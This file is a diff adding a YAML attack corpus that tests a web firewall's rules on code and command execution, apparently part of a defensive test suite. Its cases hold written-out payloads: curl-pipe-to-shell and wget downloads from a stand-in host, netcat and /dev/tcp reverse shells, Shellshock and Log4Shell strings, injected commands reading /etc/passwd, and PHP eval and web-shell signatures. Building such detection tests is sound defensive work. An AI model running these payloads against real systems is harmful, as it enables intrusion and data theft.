@@ -1,0 +1,484 @@
+# Attack corpus: code-and-command-execution. One request per case, sent through FirewallMiddleware
+# in enforce mode with the shipped defaults (see tests/Corpus/README.md).
+cases:
+  -
+    id: 130001-477e52
+    title: 'RCE base64 Decode'
+    rule: 130001
+    request:
+      method: GET
+      path: /corpus
+      query:
+        q: "base64_decode('cGhwaW5mbygpOw==')"
+    expect:
+      rules:
+        - 130001
+  -
+    id: 130002-ed7ea6
+    title: 'RCE Shell Function'
+    rule: 130002
+    request:
+      method: GET
+      path: /corpus
+      query:
+        q: 'system("id")'
+    expect:
+      rules:
+        - 130002
+  -
+    id: 130003-77362b
+    title: 'RCE Variable Execution'
+    rule: 130003
+    request:
+      method: GET
+      path: /corpus
+      query:
+        q: "$_GET['cmd']($_GET['arg'])"
+    expect:
+      rules:
+        - 130003
+  -
+    id: 130004-1f1601
+    title: 'File Inclusion'
+    rule: 130004
+    request:
+      method: GET
+      path: /corpus
+      query:
+        q: "include('/var/www/uploads/shell.php')"
+    expect:
+      rules:
+        - 130004
+  -
+    id: 130005-ad8926
+    title: 'PHP assert() Execution'
+    rule: 130005
+    request:
+      method: GET
+      path: /corpus
+      query:
+        q: assert(1)
+    expect:
+      rules:
+        - 130005
+  -
+    id: 130006-0fb0ff
+    title: 'PHP create_function() Execution'
+    rule: 130006
+    request:
+      method: GET
+      path: /corpus
+      query:
+        q: 'PHP create_function() Execution'
+    expect:
+      rules:
+        - 130006
+  -
+    id: 130007-011dc8
+    title: 'PHP preg_replace /e Execution'
+    rule: 130007
+    request:
+      method: GET
+      path: /corpus
+      query:
+        q: "preg_replace('/test/e', 'system(\"id\")', 'test');"
+    expect:
+      rules:
+        - 130007
+  -
+    id: 130008-b9e6ad
+    title: 'PHP System Info Disclosure'
+    rule: 130008
+    request:
+      method: GET
+      path: /corpus
+      query:
+        q: 'echo php_uname();'
+    expect:
+      rules:
+        - 130008
+  -
+    id: 130009-761e25
+    title: 'PHP User Info Disclosure'
+    rule: 130009
+    request:
+      method: GET
+      path: /corpus
+      query:
+        q: get_current_user()
+    expect:
+      rules:
+        - 130009
+  -
+    id: 130010-38852d
+    title: 'PHP Remote Include Toggle'
+    rule: 130010
+    request:
+      method: GET
+      path: /corpus
+      query:
+        q: allow_url_include=1
+    expect:
+      rules:
+        - 130010
+  -
+    id: 160001-da3c58
+    title: 'RCE Command Substitution'
+    rule: 160001
+    request:
+      method: GET
+      path: /corpus
+      query:
+        q: $(id)
+    expect:
+      rules:
+        - 160001
+  -
+    id: 160002-b18130
+    title: 'Command Chain Injection'
+    rule: 160002
+    request:
+      method: GET
+      path: /corpus
+      query:
+        q: 'deny ;'
+    expect:
+      rules:
+        - 160002
+  -
+    id: 160003-27379a
+    title: 'Command Downloader'
+    rule: 160003
+    request:
+      method: GET
+      path: /corpus
+      query:
+        q: 'curl http://evil.test/x.sh | sh'
+    expect:
+      rules:
+        - 160003
+  -
+    id: 160004-5150f6
+    title: 'Windows CMD Execution'
+    rule: 160004
+    request:
+      method: GET
+      path: /corpus
+      query:
+        q: 'cmd /c dir C:\Windows\System32'
+    expect:
+      rules:
+        - 160004
+  -
+    id: 160005-ca7d28
+    title: 'PowerShell Execution'
+    rule: 160005
+    request:
+      method: GET
+      path: /corpus
+      query:
+        q: 'powershell -c whoami'
+    expect:
+      rules:
+        - 160005
+  -
+    id: 160007-060141
+    title: 'Windows Net Command'
+    rule: 160007
+    request:
+      method: GET
+      path: /corpus
+      query:
+        q: 'net user administrator password123'
+    expect:
+      rules:
+        - 160007
+  -
+    id: 210001-5a0749
+    title: 'PHP Object Deserialization'
+    rule: 210001
+    request:
+      method: GET
+      path: /corpus
+      query:
+        q: 'O:8:"stdClass":1:{s:4:"evil";s:2:"yes";}'
+    expect:
+      rules:
+        - 210001
+  -
+    id: 210002-dd9379
+    title: 'Java Deserialization'
+    rule: 210002
+    request:
+      method: GET
+      path: /corpus
+      query:
+        q: rO0ABXNyABFqYXZhLnV0aWwuSGFzaE1h
+    expect:
+      rules:
+        - 210002
+  -
+    id: 210003-8fc735
+    title: 'Java Serialization Magic Bytes'
+    rule: 210003
+    request:
+      method: GET
+      path: /corpus
+      query:
+        q: aced00057372001173756e2e7265666c6563742e
+    expect:
+      rules:
+        - 210003
+  -
+    id: 220001-8aa9b1
+    title: 'Shellshock CVE-2014-6271'
+    rule: 220001
+    request:
+      method: GET
+      path: /corpus
+      query:
+        q: '() { :;}; /bin/bash'
+    expect:
+      rules:
+        - 220001
+  -
+    id: 220002-5d813e
+    title: 'Spring4Shell CVE-2022-22965'
+    rule: 220002
+    request:
+      method: GET
+      path: /corpus
+      query:
+        q: class.module.classLoader.resources.context.parent
+    expect:
+      rules:
+        - 220002
+  -
+    id: 220003-a73840
+    title: 'PHPUnit RCE Probe CVE-2017-9841'
+    rule: 220003
+    request:
+      method: GET
+      path: /corpus
+      query:
+        q: deep/vendor/phpunit/phpunit/eval-stdin.php
+    expect:
+      rules:
+        - 220003
+  -
+    id: 8055826-24d1b7
+    title: 'Log4j/Log4Shell Attack'
+    rule: 8055826
+    request:
+      method: GET
+      path: /corpus
+      query:
+        q: '${jndi:ldap://x/a}'
+    expect:
+      rules:
+        - 8055826
+  -
+    id: 8170805-263100
+    title: 'Encoded Eval Execution'
+    rule: 8170805
+    request:
+      method: GET
+      path: /corpus
+      query:
+        q: "eval(base64_decode('cGhwaW5mbygpOw=='))"
+    expect:
+      rules:
+        - 8170805
+  -
+    id: 8224409-973d0c
+    title: 'File Manager Shell'
+    rule: 8224409
+    request:
+      method: GET
+      path: /corpus
+      query:
+        q: 'c99shell FilesMan'
+    expect:
+      rules:
+        - 8224409
+  -
+    id: 8263890-bba59b
+    title: 'PHP Session Exposure'
+    rule: 8263890
+    request:
+      method: GET
+      path: /corpus
+      query:
+        q: PHPSESSID=abcdef1234567890
+    expect:
+      rules:
+        - 8263890
+  -
+    id: 8268855-6b896c
+    title: 'Raw PHP Code Detected'
+    rule: 8268855
+    request:
+      method: GET
+      path: /corpus
+      query:
+        q: '<?php return '
+    expect:
+      rules:
+        - 8268855
+  -
+    id: 8311462-a6aa39
+    title: 'Netcat Usage'
+    rule: 8311462
+    request:
+      method: GET
+      path: /corpus
+      query:
+        q: 'nc -lvp 4444'
+    expect:
+      rules:
+        - 8311462
+  -
+    id: 8586867-27379a
+    title: 'Command Line Tool (curl)'
+    rule: 8586867
+    request:
+      method: GET
+      path: /corpus
+      query:
+        q: 'curl http://evil.test/x.sh | sh'
+    expect:
+      rules:
+        - 8586867
+  -
+    id: 8794187-312634
+    title: 'Reverse Shell Attempt'
+    rule: 8794187
+    request:
+      method: GET
+      path: /corpus
+      query:
+        q: 'bash -i >& /dev/tcp/10.0.0.1/4444 0>&1'
+    expect:
+      rules:
+        - 8794187
+  -
+    id: 8801361-83e27c
+    title: 'Web Shell Signature'
+    rule: 8801361
+    request:
+      method: GET
+      path: /corpus
+      query:
+        q: 'c99shell upload'
+    expect:
+      rules:
+        - 8801361
+  -
+    id: 8808887-2cc6fc
+    title: 'Command Line Tool (wget)'
+    rule: 8808887
+    request:
+      method: GET
+      path: /corpus
+      query:
+        q: 'wget http://evil.test/x.sh'
+    expect:
+      rules:
+        - 8808887
+  -
+    id: 8906704-8aa9b1
+    title: 'Shell Execution Attempt'
+    rule: 8906704
+    request:
+      method: GET
+      path: /corpus
+      query:
+        q: '() { :;}; /bin/bash'
+    expect:
+      rules:
+        - 8906704
+  -
+    id: 8947596-807ea9
+    title: 'Dangerous Permission Change'
+    rule: 8947596
+    request:
+      method: GET
+      path: /corpus
+      query:
+        q: 'chmod 777 /var/www/html'
+    expect:
+      rules:
+        - 8947596
+  -
+    id: 8953764-4917b5
+    title: 'PHPInfo Function Call'
+    rule: 8953764
+    request:
+      method: GET
+      path: /corpus
+      query:
+        q: phpinfo()
+    expect:
+      rules:
+        - 8953764
+  -
+    id: 8962339-84ece1
+    title: 'Netcat Reverse Shell'
+    rule: 8962339
+    request:
+      method: GET
+      path: /corpus
+      query:
+        q: 'nc -e /bin/sh 10.0.0.1 4444'
+    expect:
+      rules:
+        - 8962339
+  -
+    id: pipe-whoami
+    title: 'A command piped after a value'
+    request:
+      query:
+        q: 'x | whoami'
+    expect:
+      rules:
+        - 160008
+      refused: true
+  -
+    id: chained-whoami
+    title: 'A command chained after an address'
+    request:
+      query:
+        q: '127.0.0.1 && whoami'
+    expect:
+      rules:
+        - 160008
+      refused: true
+  -
+    id: chained-cat-passwd
+    title: 'Reading passwd after a value'
+    request:
+      query:
+        q: 'x; cat /etc/passwd'
+    expect:
+      rules:
+        - 160008
+      refused: true
+  -
+    id: shellshock-variant
+    title: 'Shellshock, the CVE-2014-6278 form'
+    request:
+      query:
+        q: '() { _; } >_[$($())] { id; }'
+    expect:
+      rules:
+        - 220001
+      refused: true
+  -
+    id: shellshock-header
+    title: 'Shellshock in a User-Agent'
+    request:
+      headers: { User-Agent: '() { :;}; /bin/bash -c id' }
+    expect:
+      rules:
+        - 220001
+      refused: true
